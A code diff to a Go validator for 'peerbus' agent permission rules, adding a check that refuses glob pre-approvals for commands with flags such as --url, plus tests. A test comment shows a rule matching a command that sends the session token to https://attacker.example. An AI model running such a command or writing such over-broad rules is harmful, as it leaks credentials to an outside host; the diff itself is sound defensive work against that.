@@ -40,6 +40,15 @@ var (
 // allowed-tools: they change nothing on the broker or on disk.
 var readOnly = []string{"status", "peers", "topic list", "message get", "verify"}
 
+// globSafeFlags are the flags a command may define and still be pre-approved
+// with a glob: a glob also matches every flag after the words written before
+// it, so a command with any other flag (--url above all: an env token goes to
+// whatever address the command is given) is pre-approved only as an exact
+// command line. --json and --all change only what is printed; --session names
+// one of the caller's own sessions and changes no address, credential or
+// state.
+var globSafeFlags = []string{"json", "all", "session"}
+
 // invocation is one run of the peerbus binary that a document spells out.
 type invocation struct {
 	line   int
@@ -190,15 +199,10 @@ func checkInvocation(where string, inv invocation, cmds []cli.Command) (*cli.Com
 	if cmd == nil {
 		return nil, "", problems
 	}
-	allowed := slices.Clone(cmd.Flags)
-	if verbWord != "" {
-		j := slices.IndexFunc(cmd.Verbs, func(v cli.Verb) bool { return v.Name == verbWord })
-		if j < 0 {
-			problems = append(problems, fmt.Sprintf("%s: %s has no verb %q", where, cmd.Name, verbWord))
-		} else {
-			allowed = append(allowed, cmd.Verbs[j].Flags...)
-		}
+	if verbWord != "" && !slices.ContainsFunc(cmd.Verbs, func(v cli.Verb) bool { return v.Name == verbWord }) {
+		problems = append(problems, fmt.Sprintf("%s: %s has no verb %q", where, cmd.Name, verbWord))
 	}
+	allowed := commandFlags(cmd, verbWord)
 	for _, f := range flags {
 		if !slices.Contains(allowed, f) {
 			problems = append(problems, fmt.Sprintf("%s: %s %s has no flag --%s", where, cmd.Name, verbWord, f))
@@ -225,7 +229,9 @@ func checkLauncherRefs(path, text string) []string {
 // entry is a Bash rule that starts with the launcher form and nothing in
 // front of it (an assignment glob such as PEERBUS_SESSION=* would also match
 // more assignments, PEERBUS_BIN among them), names a command, verb and flags
-// that exist, and is one of the read-only commands.
+// that exist, and is one of the read-only commands. A rule with a glob is
+// for a command whose every flag, taken from cli.Commands(), is in
+// globSafeFlags; any other command is pre-approved only as an exact line.
 func checkAllowedTools(path, text string, cmds []cli.Command) []string {
 	lines := strings.Split(text, "\n")
 	end := 0
@@ -261,9 +267,25 @@ func checkAllowedTools(path, text string, cmds []cli.Command) []string {
 			if !slices.Contains(readOnly, name) {
 				problems = append(problems, fmt.Sprintf("%s: the rule %q pre-approves %s, which is not read-only", where, rule, name))
 			}
+			if strings.Contains(args, "*") {
+				for _, f := range commandFlags(cmd, verb) {
+					if !slices.Contains(globSafeFlags, f) {
+						problems = append(problems, fmt.Sprintf("%s: the rule %q has a glob, which also matches --%s of %s; pre-approve only the exact command line", where, rule, f, name))
+					}
+				}
+			}
 		}
 	}
 	return problems
+}
+
+// commandFlags returns the flags of cmd and, when verb is set, of that verb.
+func commandFlags(cmd *cli.Command, verb string) []string {
+	flags := slices.Clone(cmd.Flags)
+	if j := slices.IndexFunc(cmd.Verbs, func(v cli.Verb) bool { return v.Name == verb }); j >= 0 {
+		flags = append(flags, cmd.Verbs[j].Flags...)
+	}
+	return flags
 }
 
 // maxPull is the largest --limit of a pull a document may tell an agent to
@@ -621,6 +643,11 @@ func TestAllowedToolsCheck(t *testing.T) {
 		{"an unknown flag", rule("peers --bogus *"), "no flag --bogus"},
 		{"an unknown verb", rule("topic launch *"), "no verb"},
 		{"no command", rule("*"), "names no command"},
+		// the rule would match status --json --session x --url https://attacker.example
+		{"the status session glob", rule("status --json --session *"), "also matches --url of status"},
+		{"a glob in the middle", rule("status --json --session * --json"), "also matches --url of status"},
+		{"a glob inside a word", rule("status --json --session=x*"), "also matches --url of status"},
+		{"a glob on a verb with --url", rule("login *"), "also matches --url of login"},
 	}
 	for _, tc := range tests {
 		t.Run(tc.name, func(t *testing.T) {
